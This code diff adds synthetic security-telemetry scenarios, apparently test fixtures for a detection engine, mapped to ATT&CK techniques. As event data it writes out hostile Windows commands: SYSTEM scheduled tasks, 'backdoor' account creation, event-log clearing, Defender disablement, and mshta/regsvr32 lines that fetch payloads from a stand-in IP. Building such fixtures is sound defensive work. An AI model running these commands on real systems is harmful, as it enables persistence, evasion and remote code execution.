@@ -1375,6 +1375,227 @@ class BenignPowerShellBulkVariantsScenario(Scenario):
         return events, events[0]["timestamp"], end_ts
 
 
+class SuspiciousScheduledTaskScenario(Scenario):
+    """Suspicious scheduled task creation via schtasks.exe (suspicious)."""
+
+    expected_event_count = 3
+
+    def generate(
+        self, seed: int, start_time: datetime, hosts: list[str], users: list[str]
+    ) -> tuple[list[dict], str, str]:
+        rng = _deterministic_rng(seed)
+        host = rng.choice(hosts)
+        user = rng.choice(users)
+        events: list[dict] = []
+
+        suspicious_commands = [
+            'schtasks /create /tn "EvilTask" /tr "powershell.exe -enc" /ru SYSTEM /HIDESTART',
+            'schtasks /create /tn "Persistence" /tr "cmd.exe /c net user backdoor Pass /add" /ru SYSTEM /SC ONLOGON',
+            'schtasks /create /tn "Update" /tr "mshta http://198.51.100.42/payload.hta" /SC ONSTART',
+        ]
+
+        for i, cmd in enumerate(suspicious_commands):
+            ts = _iso(_add_seconds(start_time, i * 120))
+            events.append(
+                _event(
+                    event_id=f"{self.scenario_id}-evt-{i + 1:03d}",
+                    timestamp=ts,
+                    event_type="process.create",
+                    host=host,
+                    user=user,
+                    source="jsonl",
+                    process={
+                        "name": "schtasks.exe",
+                        "path": "C:\\\\Windows\\\\System32\\\\schtasks.exe",
+                        "pid": rng.randint(1000, 9999),
+                        "ppid": rng.randint(1000, 9999),
+                        "command_line": cmd,
+                        "user": user,
+                    },
+                )
+            )
+
+        end_ts = events[-1]["timestamp"]
+        return events, events[0]["timestamp"], end_ts
+
+
+class LocalAccountCreationScenario(Scenario):
+    """Local account creation via net user /add (suspicious)."""
+
+    expected_event_count = 3
+
+    def generate(
+        self, seed: int, start_time: datetime, hosts: list[str], users: list[str]
+    ) -> tuple[list[dict], str, str]:
+        rng = _deterministic_rng(seed)
+        host = rng.choice(hosts)
+        user = rng.choice(users)
+        events: list[dict] = []
+
+        commands = [
+            "net user backdoor Password123 /add",
+            "net1 user admin2 /add",
+            "NET USER suspicious /add",
+        ]
+
+        for i, cmd in enumerate(commands):
+            ts = _iso(_add_seconds(start_time, i * 120))
+            events.append(
+                _event(
+                    event_id=f"{self.scenario_id}-evt-{i + 1:03d}",
+                    timestamp=ts,
+                    event_type="process.create",
+                    host=host,
+                    user=user,
+                    source="jsonl",
+                    process={
+                        "name": "net.exe",
+                        "path": "C:\\\\Windows\\\\System32\\\\net.exe",
+                        "pid": rng.randint(1000, 9999),
+                        "ppid": rng.randint(1000, 9999),
+                        "command_line": cmd,
+                        "user": user,
+                    },
+                )
+            )
+
+        end_ts = events[-1]["timestamp"]
+        return events, events[0]["timestamp"], end_ts
+
+
+class EventLogClearingScenario(Scenario):
+    """Windows event log clearing via wevtutil cl (suspicious)."""
+
+    expected_event_count = 3
+
+    def generate(
+        self, seed: int, start_time: datetime, hosts: list[str], users: list[str]
+    ) -> tuple[list[dict], str, str]:
+        rng = _deterministic_rng(seed)
+        host = rng.choice(hosts)
+        user = rng.choice(users)
+        events: list[dict] = []
+
+        commands = [
+            "wevtutil cl Security",
+            "wevtutil cl System",
+            "wevtutil cl Application",
+        ]
+
+        for i, cmd in enumerate(commands):
+            ts = _iso(_add_seconds(start_time, i * 120))
+            events.append(
+                _event(
+                    event_id=f"{self.scenario_id}-evt-{i + 1:03d}",
+                    timestamp=ts,
+                    event_type="process.create",
+                    host=host,
+                    user=user,
+                    source="jsonl",
+                    process={
+                        "name": "wevtutil.exe",
+                        "path": "C:\\\\Windows\\\\System32\\\\wevtutil.exe",
+                        "pid": rng.randint(1000, 9999),
+                        "ppid": rng.randint(1000, 9999),
+                        "command_line": cmd,
+                        "user": user,
+                    },
+                )
+            )
+
+        end_ts = events[-1]["timestamp"]
+        return events, events[0]["timestamp"], end_ts
+
+
+class DisableDefenderScenario(Scenario):
+    """Windows Defender disablement (suspicious)."""
+
+    expected_event_count = 3
+
+    def generate(
+        self, seed: int, start_time: datetime, hosts: list[str], users: list[str]
+    ) -> tuple[list[dict], str, str]:
+        rng = _deterministic_rng(seed)
+        host = rng.choice(hosts)
+        user = rng.choice(users)
+        events: list[dict] = []
+
+        commands = [
+            "Set-MpPreference -DisableRealtimeMonitoring $true",
+            "sc stop WinDefend",
+            "dism /online /Remove-ProvisionedAppxPackage /PackageName:Microsoft.WindowsDefender",
+        ]
+
+        for i, cmd in enumerate(commands):
+            ts = _iso(_add_seconds(start_time, i * 120))
+            events.append(
+                _event(
+                    event_id=f"{self.scenario_id}-evt-{i + 1:03d}",
+                    timestamp=ts,
+                    event_type="process.create",
+                    host=host,
+                    user=user,
+                    source="jsonl",
+                    process={
+                        "name": "powershell.exe",
+                        "path": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+                        "pid": rng.randint(1000, 9999),
+                        "ppid": rng.randint(1000, 9999),
+                        "command_line": cmd,
+                        "user": user,
+                    },
+                )
+            )
+
+        end_ts = events[-1]["timestamp"]
+        return events, events[0]["timestamp"], end_ts
+
+
+class LolbinProxyExecutionScenario(Scenario):
+    """LOLBin proxy execution via mshta/rundll32/regsvr32 (suspicious)."""
+
+    expected_event_count = 3
+
+    def generate(
+        self, seed: int, start_time: datetime, hosts: list[str], users: list[str]
+    ) -> tuple[list[dict], str, str]:
+        rng = _deterministic_rng(seed)
+        host = rng.choice(hosts)
+        user = rng.choice(users)
+        events: list[dict] = []
+
+        commands = [
+            "mshta http://198.51.100.42/payload.hta",
+            "rundll32.exe evil.dll,DllRegisterServer",
+            "regsvr32 /s /n /u http://198.51.100.42/sct.sct",
+        ]
+
+        for i, cmd in enumerate(commands):
+            binary = cmd.split()[0]
+            ts = _iso(_add_seconds(start_time, i * 120))
+            events.append(
+                _event(
+                    event_id=f"{self.scenario_id}-evt-{i + 1:03d}",
+                    timestamp=ts,
+                    event_type="process.create",
+                    host=host,
+                    user=user,
+                    source="jsonl",
+                    process={
+                        "name": binary,
+                        "path": f"C:\\\\Windows\\\\System32\\\\{binary}",
+                        "pid": rng.randint(1000, 9999),
+                        "ppid": rng.randint(1000, 9999),
+                        "command_line": cmd,
+                        "user": user,
+                    },
+                )
+            )
+
+        end_ts = events[-1]["timestamp"]
+        return events, events[0]["timestamp"], end_ts
+
+
 class ScenarioLibrary:
     """Collection of scenario templates."""
 
@@ -1633,6 +1854,66 @@ class ScenarioLibrary:
                 expected_severity_range="info",
                 att_ck_candidate_mappings=(),
                 explanation="Bulk benign PowerShell variants — RemoteSigned policy, NoProfile, Get-Process/Get-Service/Get-ChildItem, benign encoded command; no execution policy bypass.",
+            )
+        )
+        self.register(
+            SuspiciousScheduledTaskScenario(
+                scenario_id="scenario-st-020",
+                dataset_id="sentinelforge-ds-001",
+                expected_behaviour="3 suspicious scheduled task creations via schtasks.exe with hidden, SYSTEM, and suspicious action indicators",
+                classification="suspicious",
+                expected_detection_category="scheduled_task",
+                expected_severity_range="high",
+                att_ck_candidate_mappings=("T1053.005",),
+                explanation="Suspicious scheduled task creation via schtasks.exe — hidden task, SYSTEM context, and suspicious action indicators consistent with T1053.005.",
+            )
+        )
+        self.register(
+            LocalAccountCreationScenario(
+                scenario_id="scenario-st-021",
+                dataset_id="sentinelforge-ds-001",
+                expected_behaviour="3 local account creations via net user /add, including suspicious account names",
+                classification="suspicious",
+                expected_detection_category="local_account_creation",
+                expected_severity_range="high",
+                att_ck_candidate_mappings=("T1136.001",),
+                explanation="Local account creation via net user /add — consistent with T1136.001 for persistence.",
+            )
+        )
+        self.register(
+            EventLogClearingScenario(
+                scenario_id="scenario-st-022",
+                dataset_id="sentinelforge-ds-001",
+                expected_behaviour="3 Windows event log clearings via wevtutil cl targeting Security, System, and Application logs",
+                classification="suspicious",
+                expected_detection_category="event_log_clearing",
+                expected_severity_range="high",
+                att_ck_candidate_mappings=("T1070.001",),
+                explanation="Event log clearing via wevtutil cl — consistent with T1070.001 under Defense Impairment (TA0112).",
+            )
+        )
+        self.register(
+            DisableDefenderScenario(
+                scenario_id="scenario-st-023",
+                dataset_id="sentinelforge-ds-001",
+                expected_behaviour="3 Windows Defender disablement attempts via Set-MpPreference, sc stop, and DISM",
+                classification="suspicious",
+                expected_detection_category="disable_defender",
+                expected_severity_range="critical",
+                att_ck_candidate_mappings=("T1562.001",),
+                explanation="Windows Defender disablement — consistent with T1562.001 under Defense Impairment (TA0112).",
+            )
+        )
+        self.register(
+            LolbinProxyExecutionScenario(
+                scenario_id="scenario-st-024",
+                dataset_id="sentinelforge-ds-001",
+                expected_behaviour="3 LOLBin proxy executions via mshta, rundll32, and regsvr32 with suspicious indicators",
+                classification="suspicious",
+                expected_detection_category="lolbin_proxy_execution",
+                expected_severity_range="high",
+                att_ck_candidate_mappings=("T1218",),
+                explanation="LOLBin proxy execution via mshta/rundll32/regsvr32 — consistent with T1218 under Stealth (TA0005).",
             )
         )
 
